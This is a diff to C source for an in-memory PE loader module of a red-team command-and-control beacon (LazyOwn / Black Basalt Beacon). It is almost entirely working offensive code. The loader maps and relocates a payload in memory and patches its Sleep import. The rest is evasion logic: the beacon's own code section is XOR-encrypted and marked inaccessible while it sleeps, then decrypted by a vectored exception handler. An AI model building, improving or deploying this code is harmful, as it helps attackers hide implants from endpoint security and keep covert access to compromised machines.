@@ -1,3 +1,14 @@
+/*
+ * This file is part of Black Basalt Beacon / LazyOwn.
+ * SPDX-License-Identifier: LicenseRef-AGPL-NOAI-1.0
+ *
+ * Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
+ *
+ * Licensed under the AGPLv3 plus the NOAI terms of the
+ * AGPLv3 + NO ANTHROPIC + NO OPENAI + NO GOOGLE + NO XAI
+ * License (AGPL-NOAI-1.0). See the LICENSE file in this
+ * repository for the complete terms.
+ */
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
 #include "beacon.h"
@@ -70,12 +81,13 @@ extern PVOID __imp_LocalFree;
 extern PVOID __imp_RtlZeroMemory;
 extern PVOID __imp_RtlCopyMemory;
 extern PVOID __imp_GetCurrentProcess;
+extern PVOID __imp_GetModuleHandleA;
 
 // ================================
 // TIPOS
 // ================================
 typedef struct { LPVOID data; SIZE_T len; } DATA;
-typedef struct { BYTE stub[16]; FARPROC origSleep; } SLEEP_HOOK;
+typedef struct { BYTE stub[16]; FARPROC origSleep; void *pNtDelayExecution; BOOL installed; } SLEEP_HOOK;
 typedef struct { LPVOID addr; SIZE_T size; BOOL enc; DWORD key; DWORD oldProt; } FLUX_CTX;
 
 // ================================
@@ -102,7 +114,6 @@ static LONG CALLBACK VEH(PEXCEPTION_POINTERS p) {
     ULONG64 base = (ULONG64)g_flux.addr;
     ULONG64 end = base + g_flux.size;
     if (ip >= base && ip < end) {
-        BeaconPrintf(CALLBACK_OUTPUT, "[VEH] AV en .text – descifrando y restaurando RX\n");
         DWORD old;
         ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_READWRITE, &old);
         if (g_flux.enc) {
@@ -110,17 +121,18 @@ static LONG CALLBACK VEH(PEXCEPTION_POINTERS p) {
             for (SIZE_T i = 0; i < g_flux.size; i++) b[i] ^= (BYTE)(g_flux.key >> (8 * (i & 3)));
             g_flux.enc = FALSE;
         }
-        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_EXECUTE_READ, &old);
+        DWORD restore = g_flux.oldProt ? g_flux.oldProt : PAGE_EXECUTE_READ;
+        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, restore, &old);
         return EXCEPTION_CONTINUE_EXECUTION;
     }
     return EXCEPTION_CONTINUE_SEARCH;
 }
 
 // ================================
-// TRAMPOLÍN + HOOK SLEEP
+// TRAMPOLIN + HOOK SLEEP (sin remove/reinstall)
 // ================================
 static BOOL InstallHook(BYTE* target, LPVOID hook, BYTE* backup) {
-    BYTE tramp[16] = { 0x48, 0xB8, 0,0,0,0,0,0,0,0, 0xFF, 0xE0 };
+    BYTE tramp[16] = { 0x48, 0xB8, 0,0,0,0,0,0,0,0, 0xFF, 0xE0, 0x90,0x90,0x90,0x90 };
     *(LPVOID*)(tramp + 2) = hook;
     DWORD old;
     if (!((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(target, 16, PAGE_EXECUTE_READWRITE, &old)) return FALSE;
@@ -141,30 +153,47 @@ static void RemoveHook(BYTE* target, BYTE* backup) {
     ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(target, 16, old, &old);
 }
 
+static void flux_encrypt(void) {
+    if (!g_flux.addr || !g_flux.size || g_flux.enc) return;
+    DWORD old = 0;
+    if (!((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_READWRITE, &old))
+        return;
+    g_flux.oldProt = old;
+    BYTE* b = (BYTE*)g_flux.addr;
+    for (SIZE_T i = 0; i < g_flux.size; i++) b[i] ^= (BYTE)(g_flux.key >> (8 * (i & 3)));
+    g_flux.enc = TRUE;
+    ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_NOACCESS, &old);
+}
+
+static void flux_decrypt(void) {
+    if (!g_flux.addr || !g_flux.size || !g_flux.enc) return;
+    DWORD old = 0;
+    if (!((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_READWRITE, &old))
+        return;
+    BYTE* b = (BYTE*)g_flux.addr;
+    for (SIZE_T i = 0; i < g_flux.size; i++) b[i] ^= (BYTE)(g_flux.key >> (8 * (i & 3)));
+    g_flux.enc = FALSE;
+    DWORD restore = g_flux.oldProt ? g_flux.oldProt : PAGE_EXECUTE_READ;
+    ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, restore, &old);
+}
+
 static void WINAPI HookedSleep(DWORD ms) {
-    if (g_flux.addr && g_flux.size && !g_flux.enc) {
-        BeaconPrintf(CALLBACK_OUTPUT, "[SLEEP] Cifrando .text\n");
-        DWORD old;
-        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_READWRITE, &old);
-        BYTE* b = (BYTE*)g_flux.addr;
-        for (SIZE_T i = 0; i < g_flux.size; i++) b[i] ^= (BYTE)(g_flux.key >> (8 * (i & 3)));
-        g_flux.enc = TRUE;
-        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_NOACCESS, &old);
+    flux_encrypt();
+
+    if (g_hook.pNtDelayExecution) {
+        typedef NTSTATUS (NTAPI *pNtDelayExecution_t)(BOOLEAN, PLARGE_INTEGER);
+        pNtDelayExecution_t pNtDelayExecution = (pNtDelayExecution_t)g_hook.pNtDelayExecution;
+        LARGE_INTEGER li;
+        if (ms == 0xFFFFFFFFUL) {
+            li.QuadPart = -(LONGLONG)3600000LL * 10000LL;
+            for (;;) pNtDelayExecution(FALSE, &li);
+        } else {
+            li.QuadPart = -(LONGLONG)ms * 10000LL;
+            pNtDelayExecution(FALSE, &li);
+        }
     }
 
-    RemoveHook((BYTE*)g_hook.origSleep, g_hook.stub);
-    ((void(WINAPI*)(DWORD))g_hook.origSleep)(ms);
-    InstallHook((BYTE*)g_hook.origSleep, (LPVOID)HookedSleep, g_hook.stub);
-
-    if (g_flux.addr && g_flux.size && g_flux.enc) {
-        BeaconPrintf(CALLBACK_OUTPUT, "[SLEEP] Descifrando .text\n");
-        DWORD old;
-        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_READWRITE, &old);
-        BYTE* b = (BYTE*)g_flux.addr;
-        for (SIZE_T i = 0; i < g_flux.size; i++) b[i] ^= (BYTE)(g_flux.key >> (8 * (i & 3)));
-        g_flux.enc = FALSE;
-        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_EXECUTE_READ, &old);
-    }
+    flux_decrypt();
 }
 
 // ================================
@@ -246,6 +275,112 @@ DWORD WINAPI RunPE(LPVOID lpParameter) {
     return 0;
 }
 
+static int patch_sleep_import(PVOID modulePtr, void *hook) {
+    IMAGE_DATA_DIRECTORY* importsDir = GetPEDirectory(modulePtr, IMAGE_DIRECTORY_ENTRY_IMPORT);
+    if (!importsDir) return 0;
+    int patched = 0;
+    size_t maxSize = importsDir->Size;
+    size_t impAddr = importsDir->VirtualAddress;
+    for (size_t parsed = 0; parsed < maxSize; parsed += sizeof(IMAGE_IMPORT_DESCRIPTOR)) {
+        IMAGE_IMPORT_DESCRIPTOR* desc = (IMAGE_IMPORT_DESCRIPTOR*)((char*)modulePtr + impAddr + parsed);
+        if (desc->OriginalFirstThunk == 0 && desc->FirstThunk == 0) break;
+        size_t call_via = desc->FirstThunk;
+        size_t thunk_addr = desc->OriginalFirstThunk ? desc->OriginalFirstThunk : desc->FirstThunk;
+        if (!thunk_addr) continue;
+        for (size_t off = 0;; off += sizeof(IMAGE_THUNK_DATA)) {
+            IMAGE_THUNK_DATA* orig = (IMAGE_THUNK_DATA*)((char*)modulePtr + thunk_addr + off);
+            IMAGE_THUNK_DATA* iat = (IMAGE_THUNK_DATA*)((char*)modulePtr + call_via + off);
+            if (orig->u1.AddressOfData == 0) break;
+            if (IMAGE_SNAP_BY_ORDINAL(orig->u1.Ordinal)) continue;
+            PIMAGE_IMPORT_BY_NAME by_name = (PIMAGE_IMPORT_BY_NAME)((char*)modulePtr + orig->u1.AddressOfData);
+            if (my_stricmp((char*)by_name->Name, "Sleep") != 0) continue;
+            DWORD old = 0;
+            if (((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(iat, sizeof(ULONG_PTR), PAGE_READWRITE, &old)) {
+                iat->u1.Function = (ULONG_PTR)hook;
+                ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(iat, sizeof(ULONG_PTR), old, &old);
+                patched++;
+            }
+        }
+    }
+    return patched;
+}
+
+static DWORD section_protection_fluc(DWORD ch) {
+    BOOL ex = (ch & IMAGE_SCN_MEM_EXECUTE) != 0;
+    BOOL rd = (ch & IMAGE_SCN_MEM_READ) != 0;
+    BOOL wr = (ch & IMAGE_SCN_MEM_WRITE) != 0;
+    if (ex) {
+        if (wr) return PAGE_EXECUTE_READWRITE;
+        if (rd) return PAGE_EXECUTE_READ;
+        return PAGE_EXECUTE;
+    }
+    if (wr) return PAGE_READWRITE;
+    if (rd) return PAGE_READONLY;
+    return PAGE_NOACCESS;
+}
+
+static BOOL ApplyRelocations_fluc(BYTE* pImageBase, IMAGE_NT_HEADERS* ntHeader, ULONG_PTR delta) {
+    if (!delta) return TRUE;
+    IMAGE_DATA_DIRECTORY* relocDir = &ntHeader->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
+    if (!relocDir->VirtualAddress || !relocDir->Size) return TRUE;
+    DWORD imgSize = ntHeader->OptionalHeader.SizeOfImage;
+    if (relocDir->VirtualAddress > imgSize || relocDir->Size > imgSize - relocDir->VirtualAddress)
+        return FALSE;
+    BYTE* base = pImageBase + relocDir->VirtualAddress;
+    DWORD off = 0;
+    while (off + sizeof(IMAGE_BASE_RELOCATION) <= relocDir->Size) {
+        IMAGE_BASE_RELOCATION* block = (IMAGE_BASE_RELOCATION*)(base + off);
+        if (block->SizeOfBlock < sizeof(IMAGE_BASE_RELOCATION)) break;
+        DWORD entries = (block->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
+        WORD* item = (WORD*)(block + 1);
+        for (DWORD i = 0; i < entries; i++) {
+            WORD type = item[i] >> 12;
+            WORD rva = item[i] & 0x0FFF;
+            ULONG_PTR target = (ULONG_PTR)block->VirtualAddress + rva;
+            if (type == IMAGE_REL_BASED_DIR64) {
+                if (target + sizeof(ULONG_PTR) > imgSize) continue;
+                ULONG_PTR* ptr = (ULONG_PTR*)(pImageBase + target);
+                *ptr = (ULONG_PTR)((BYTE*)*ptr + delta);
+            } else if (type == IMAGE_REL_BASED_HIGHLOW) {
+                if (target + sizeof(DWORD) > imgSize) continue;
+                DWORD* ptr = (DWORD*)(pImageBase + target);
+                *ptr = (DWORD)(*ptr + (DWORD)delta);
+            }
+        }
+        off += block->SizeOfBlock;
+    }
+    return TRUE;
+}
+
+static void find_host_text(LPVOID* outAddr, SIZE_T* outSize) {
+    HMODULE (WINAPI *pGetModuleHandleA)(LPCSTR) = (HMODULE(WINAPI*)(LPCSTR))__imp_GetModuleHandleA;
+    if (!pGetModuleHandleA) return;
+    BYTE* host = (BYTE*)pGetModuleHandleA(NULL);
+    if (!host) return;
+    IMAGE_NT_HEADERS* nt = (IMAGE_NT_HEADERS*)GetNTHeaders((char*)host);
+    if (!nt) return;
+    IMAGE_SECTION_HEADER* sec = (IMAGE_SECTION_HEADER*)((char*)nt + sizeof(DWORD) + sizeof(IMAGE_FILE_HEADER) + nt->FileHeader.SizeOfOptionalHeader);
+    int best = -1;
+    SIZE_T best_sz = 0;
+    for (int i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        SIZE_T sz = sec[i].Misc.VirtualSize;
+        if (sz == 0) sz = sec[i].SizeOfRawData;
+        if (my_stricmp((char*)sec[i].Name, ".text") == 0) {
+            best = i;
+            best_sz = sz;
+            break;
+        }
+        if ((sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) && sz > best_sz) {
+            best = i;
+            best_sz = sz;
+        }
+    }
+    if (best >= 0 && best_sz > 0) {
+        *outAddr = host + sec[best].VirtualAddress;
+        *outSize = best_sz;
+    }
+}
+
 void PELoader(char* data, DWORD datasize) {
     if (!data || datasize == 0) return;
 
@@ -271,8 +406,9 @@ void PELoader(char* data, DWORD datasize) {
         return;
     }
 
+    ULONG_PTR originalImageBase = ntHeader->OptionalHeader.ImageBase;
     IMAGE_DATA_DIRECTORY* relocDir = GetPEDirectory(data, IMAGE_DIRECTORY_ENTRY_BASERELOC);
-    LPVOID preferAddr = (LPVOID)ntHeader->OptionalHeader.ImageBase;
+    LPVOID preferAddr = (LPVOID)originalImageBase;
 
     HMODULE hNtdll = pLoadLibraryA("ntdll.dll");
     if (hNtdll) {
@@ -281,12 +417,17 @@ void PELoader(char* data, DWORD datasize) {
         if (NtUnmapViewOfSection) NtUnmapViewOfSection((HANDLE)(LONG_PTR)-1, preferAddr);
     }
 
-    BYTE* pImageBase = (BYTE*)pVirtualAlloc_fn(preferAddr, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    BYTE* pImageBase = (BYTE*)pVirtualAlloc_fn(preferAddr, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     if (!pImageBase && relocDir) {
-        pImageBase = (BYTE*)pVirtualAlloc_fn(NULL, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        pImageBase = (BYTE*)pVirtualAlloc_fn(NULL, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     }
     if (!pImageBase) {
         BeaconPrintf(CALLBACK_ERROR, "[-] VirtualAlloc failed\n");
+        return;
+    }
+    if ((LPVOID)pImageBase != preferAddr && !relocDir) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] ImageBase occupied and no .reloc\n");
+        pVirtualFree_fn(pImageBase, 0, MEM_RELEASE);
         return;
     }
 
@@ -295,12 +436,21 @@ void PELoader(char* data, DWORD datasize) {
 
     IMAGE_SECTION_HEADER* sec = (IMAGE_SECTION_HEADER*)((char*)ntHeader + sizeof(DWORD) + sizeof(IMAGE_FILE_HEADER) + ntHeader->FileHeader.SizeOfOptionalHeader);
     for (int i = 0; i < ntHeader->FileHeader.NumberOfSections; i++) {
-        if (sec[i].PointerToRawData + sec[i].SizeOfRawData > datasize) {
+        if (sec[i].SizeOfRawData == 0) continue;
+        unsigned long long raw_end = (unsigned long long)sec[i].PointerToRawData + sec[i].SizeOfRawData;
+        if (raw_end > datasize) {
             BeaconPrintf(CALLBACK_ERROR, "[-] Section %d out of bounds\n", i);
             pVirtualFree_fn(pImageBase, 0, MEM_RELEASE);
             return;
         }
         my_memcpy(pImageBase + sec[i].VirtualAddress, data + sec[i].PointerToRawData, sec[i].SizeOfRawData);
+    }
+
+    ULONG_PTR delta = (ULONG_PTR)pImageBase - originalImageBase;
+    if (!ApplyRelocations_fluc(pImageBase, ntHeader, delta)) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] Relocations failed\n");
+        pVirtualFree_fn(pImageBase, 0, MEM_RELEASE);
+        return;
     }
 
     if (!RepairIAT(pImageBase)) {
@@ -309,36 +459,51 @@ void PELoader(char* data, DWORD datasize) {
         return;
     }
 
-    // === FLUCTUACIÓN OPCIONAL ===
+    DWORD imgSize = ntHeader->OptionalHeader.SizeOfImage;
+    for (int i = 0; i < ntHeader->FileHeader.NumberOfSections; i++) {
+        DWORD vsize = sec[i].Misc.VirtualSize;
+        if (vsize == 0) vsize = sec[i].SizeOfRawData;
+        if (vsize == 0 || sec[i].VirtualAddress >= imgSize) continue;
+        if (vsize > imgSize - sec[i].VirtualAddress) vsize = imgSize - sec[i].VirtualAddress;
+        DWORD oldProt = 0;
+        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(
+            pImageBase + sec[i].VirtualAddress, vsize,
+            section_protection_fluc(sec[i].Characteristics), &oldProt);
+    }
+    if (ntHeader->OptionalHeader.SizeOfHeaders) {
+        DWORD oldProt = 0;
+        ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(
+            pImageBase, ntHeader->OptionalHeader.SizeOfHeaders, PAGE_READONLY, &oldProt);
+    }
+
+    // === FLUCTUACIÓN OPCIONAL sobre el .text del BEACON (host), no del PE ===
     if (g_enableFlux) {
-        for (int i = 0; i < ntHeader->FileHeader.NumberOfSections; i++) {
-            if (my_stricmp((char*)sec[i].Name, ".text") == 0) {
-                g_flux.addr = pImageBase + sec[i].VirtualAddress;
-                g_flux.size = sec[i].SizeOfRawData;
-                g_flux.key  = 0xDEADBEEF;
-                g_flux.enc  = FALSE;
+        LPVOID hostText = NULL;
+        SIZE_T hostSize = 0;
+        find_host_text(&hostText, &hostSize);
+        if (hostText && hostSize) {
+            g_flux.addr = hostText;
+            g_flux.size = hostSize;
+            g_flux.key  = 0xDEADBEEF;
+            g_flux.enc  = FALSE;
+            g_flux.oldProt = PAGE_EXECUTE_READ;
 
-                // VEH
-                FARPROC pAddVeh = pGetProcAddress(hKernel32, "AddVectoredExceptionHandler");
-                if (pAddVeh) {
-                    g_vehHandle = ((PVOID(WINAPI*)(ULONG, PVECTORED_EXCEPTION_HANDLER))pAddVeh)(1, VEH);
-                    BeaconPrintf(CALLBACK_OUTPUT, "[+] VEH instalado\n");
-                }
-
-                // Sleep hook
-                g_hook.origSleep = pGetProcAddress(hKernel32, "Sleep");
-                if (g_hook.origSleep) {
-                    if (InstallHook((BYTE*)g_hook.origSleep, (LPVOID)HookedSleep, g_hook.stub)) {
-                        BeaconPrintf(CALLBACK_OUTPUT, "[+] Sleep hook instalado\n");
-                    }
-                }
-
-                // Marcar .text como NOACCESS
-                DWORD old;
-                ((BOOL(WINAPI*)(LPVOID, SIZE_T, DWORD, PDWORD))__imp_VirtualProtect)(g_flux.addr, g_flux.size, PAGE_NOACCESS, &old);
-                BeaconPrintf(CALLBACK_OUTPUT, "[+] .text marcado como NOACCESS\n");
-                break;
+            FARPROC pAddVeh = pGetProcAddress(hKernel32, "AddVectoredExceptionHandler");
+            if (pAddVeh) {
+                g_vehHandle = ((PVOID(WINAPI*)(ULONG, PVECTORED_EXCEPTION_HANDLER))pAddVeh)(1, VEH);
+                BeaconPrintf(CALLBACK_OUTPUT, "[+] VEH instalado\n");
             }
+
+            if (hNtdll)
+                g_hook.pNtDelayExecution = (void*)pGetProcAddress(hNtdll, "NtDelayExecution");
+            if (g_hook.pNtDelayExecution && g_flux.addr) {
+                if (patch_sleep_import(pImageBase, (void*)HookedSleep) > 0) {
+                    g_hook.installed = TRUE;
+                    BeaconPrintf(CALLBACK_OUTPUT, "[+] Sleep hook instalado (IAT payload)\n");
+                }
+            }
+        } else {
+            BeaconPrintf(CALLBACK_ERROR, "[-] No se encontro .text del host para fluctuacion\n");
         }
     }
 
@@ -353,6 +518,20 @@ void PELoader(char* data, DWORD datasize) {
         void (*ep)() = (void(*)())entryPoint;
         ep();
     }
+
+    // Limpiar TODO antes de volver: COFFLoader libera las secciones al salir go()
+    if (g_hook.installed) {
+        g_hook.installed = FALSE;
+    }
+    if (g_vehHandle) {
+        FARPROC pRemoveVeh = pGetProcAddress(hKernel32, "RemoveVectoredExceptionHandler");
+        if (pRemoveVeh)
+            ((ULONG(WINAPI*)(PVOID))pRemoveVeh)(g_vehHandle);
+        g_vehHandle = NULL;
+    }
+    flux_decrypt();
+    g_flux.addr = NULL;
+    g_flux.size = 0;
 }
 
 // ================================
